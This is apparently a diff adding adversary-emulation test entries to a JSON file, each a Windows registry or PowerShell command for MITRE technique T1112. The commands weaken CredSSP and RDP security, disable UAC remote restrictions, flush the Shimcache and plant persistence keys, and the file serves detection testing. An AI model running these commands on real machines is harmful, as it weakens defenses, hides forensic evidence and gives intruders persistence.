+      "name": "Activities To Disable Microsoft [FIDO Aka Fast IDentity Online] Authentication Detected By Modified Registry Value.",
+      "auto_generated_guid": "ffeddced-bb9f-49c6-97f0-3d07a509bf94",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FIDO\" /v \"AllowExternalDeviceSignon\" /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Scarab Ransomware Defense Evasion Activities",
+      "auto_generated_guid": "ca8ba39c-3c5a-459f-8e15-280aec65a910",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\CredSSP\\Parameters\" /v AllowEncryptionOracle /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Remote Desktop Anti-Alias Setting Through Registry",
+      "auto_generated_guid": "61d35188-f113-4334-8245-8c6556d43909",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_LOCAL_MACHINE\\Software\\Policies\\Microsoft\\Windows NT\\Terminal Services\" /v \"DisableRemoteDesktopAntiAlias\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Remote Desktop Security Settings Through Registry",
+      "auto_generated_guid": "4b81bcfa-fb0a-45e9-90c2-e3efe5160140",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_LOCAL_MACHINE\\Software\\Policies\\Microsoft\\Windows NT\\Terminal Services\" /v \"DisableSecuritySettings\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disabling ShowUI Settings of Windows Error Reporting (WER)",
+      "auto_generated_guid": "09147b61-40f6-4b2a-b6fb-9e73a3437c96",
+      "executor": "command_prompt",
+      "command": "reg add \"HKCU\\Software\\Microsoft\\Windows\\Windows Error Reporting\" /v DontShowUI /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Enable Proxy Settings",
+      "auto_generated_guid": "eb0ba433-63e5-4a8c-a9f0-27c4192e1336",
+      "executor": "command_prompt",
+      "command": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyEnable /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Set-Up Proxy Server",
+      "auto_generated_guid": "d88a3d3b-d016-4939-a745-03638aafd21b",
+      "executor": "command_prompt",
+      "command": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /t REG_SZ /d \"proxy.atomic-test.com:8080\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "RDP Authentication Level Override",
+      "auto_generated_guid": "7e7b62e9-5f83-477d-8935-48600f38a3c6",
+      "executor": "command_prompt",
+      "command": "reg add \"HKCU\\Software\\Microsoft\\Terminal Server Client\" /v AuthenticationLevelOverride /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Enable RDP via Registry (fDenyTSConnections)",
+      "auto_generated_guid": "16bdbe52-371c-4ccf-b708-79fba61f1db4",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Prefetch Through Registry",
+      "auto_generated_guid": "7979dd41-2045-48b2-a54e-b1bc2415c9da",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management\\PrefetchParameters\" /v \"EnablePrefetcher\" /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Setting Shadow key in Registry for RDP Shadowing",
+      "auto_generated_guid": "ac494fe5-81a4-4897-af42-e774cf005ecb",
+      "executor": "powershell",
+      "command": "$s= New-CimSession -Computername #{server_name} -SessionOption (New-CimSessionOption -Protocol Dcom)\nGet-CimInstance -Namespace ROOT\\StandardCimv2 -ClassName MSFT_NetFirewallRule -Filter 'DisplayName=\"Remote Desktop - Shadow (TCP-In)\"' -CimSession $s | Invoke-CimMethod -MethodName Enable\nInvoke-CimMethod -ClassName StdRegProv -MethodName SetDWORDValue -Arguments @{hDefKey=[uint32]2147483650; sSubKeyName=\"Software\\Policies\\Microsoft\\Windows NT\\Terminal Services\"; sValueName=\"shadow\"; uValue=[uint32]2} -CimSession $s"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Flush Shimcache",
+      "auto_generated_guid": "ecbd533e-b45d-4239-aeff-b857c6f6d68b",
+      "executor": "command_prompt",
+      "command": "Rundll32.exe apphelp.dll,ShimFlushCache"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Remote Desktop Protocol",
+      "auto_generated_guid": "5f8e36de-37ca-455e-b054-a2584f043c06",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Enforce Smart Card Authentication Through Registry",
+      "auto_generated_guid": "4c4bf587-fe7f-448f-ba8d-1ecec9db88be",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v scforceoption /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Requires the BitLocker PIN for Pre-boot authentication",
+      "auto_generated_guid": "26fc7375-a551-4336-90d7-3f2817564304",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UseAdvancedStartup /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify EnableBDEWithNoTPM Registry entry",
+      "auto_generated_guid": "bacb3e73-8161-43a9-8204-a69fe0e4b482",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v EnableBDEWithNoTPM /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UseTPM Registry entry",
+      "auto_generated_guid": "7c8c7bd8-0a5c-4514-a6a3-0814c5a98cf0",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UseTPM /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UseTPMPIN Registry entry",
+      "auto_generated_guid": "10b33fb0-c58b-44cd-8599-b6da5ad6384c",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UseTPMPIN /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UseTPMKey Registry entry",
+      "auto_generated_guid": "c8480c83-a932-446e-a919-06a1fd1e512a",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UseTPMKey /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UseTPMKeyPIN Registry entry",
+      "auto_generated_guid": "02d8b9f7-1a51-4011-8901-2d55cca667f9",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UseTPMKeyPIN /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify EnableNonTPM Registry entry",
+      "auto_generated_guid": "e672a340-a933-447c-954c-d68db38a09b1",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v EnableNonTPM /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UsePartialEncryptionKey Registry entry",
+      "auto_generated_guid": "b5169fd5-85c8-4b2c-a9b6-64cc0b9febef",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UsePartialEncryptionKey /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify UsePIN Registry entry",
+      "auto_generated_guid": "3ac0b30f-532f-43c6-8f01-fb657aaed7e4",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\FVE\" /v UsePIN /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Abusing Windows TelemetryController Registry Key for Persistence",
+      "auto_generated_guid": "4469192c-2d2d-4a3a-9758-1f31d937a92b",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\TelemetryController\\#{new_key}\" /t REG_SZ /v Command /d #{new_executable} /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify RDP-Tcp Initial Program Registry Entry",
+      "auto_generated_guid": "c691cee2-8d17-4395-b22f-00644c7f1c2d",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v fInheritInitialProgram /t REG_DWORD /d 1 /f\nreg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v InitialProgram /t REG_SZ /d \"C:\\Windows\\System32\\notepad.exe\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Abusing MyComputer Disk Cleanup Path for Persistence",
+      "auto_generated_guid": "f2915249-4485-42e2-96b7-9bf34328d497",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\MyComputer\\cleanuppath\" /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\notepad.exe\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Abusing MyComputer Disk Fragmentation Path for Persistence",
+      "auto_generated_guid": "3235aafe-b49d-451b-a1f1-d979fa65ddaf",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\MyComputer\\DefragPath\" /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\notepad.exe\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Abusing MyComputer Disk Backup Path for Persistence",
+      "auto_generated_guid": "599f3b5c-0323-44ed-bb63-4551623bf675",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\MyComputer\\BackupPath\" /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\notepad.exe\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Adding custom paths for application execution",
+      "auto_generated_guid": "573d15da-c34e-4c59-a7d2-18f20d92dfa3",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\#{app_name}\" /t REG_SZ /d #{new_path} /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Turla Mosquito - Store Backdoor Path in OneDriveUpdate Registry Key",
+      "auto_generated_guid": "b6a03947-452c-4137-afaa-112b3c924fd6",
+      "executor": "powershell",
+      "command": "$updateKey = \"HKCU:\\Software\\Microsoft\\Windows\\OneDriveUpdate\"\nNew-Item -Path $updateKey -Force | Out-Null\nSet-ItemProperty -Path $updateKey -Name 'explorer.exe' -Value '%SystemRoot%\\system32\\EhStorShell.dll;{d9144dcd-e998-4eca-ab6a-dcd83ccba16d};new'\nSet-Item -Path $updateKey -Value '%APPDATA%\\Adobe\\Acrobat\\9.0\\AdobeSysFnt09.pdb'\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable UAC remote restrictions via LocalAccountTokenFilterPolicy",
+      "auto_generated_guid": "e8c7c404-b669-4cf9-bafd-fdad89a5bbb1",
+      "executor": "powershell",
+      "command": "Set-ItemProperty -Path \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" -Name \"LocalAccountTokenFilterPolicy\" -Type DWord -Value 1 -Force\n"
+    }
+  ]
+}
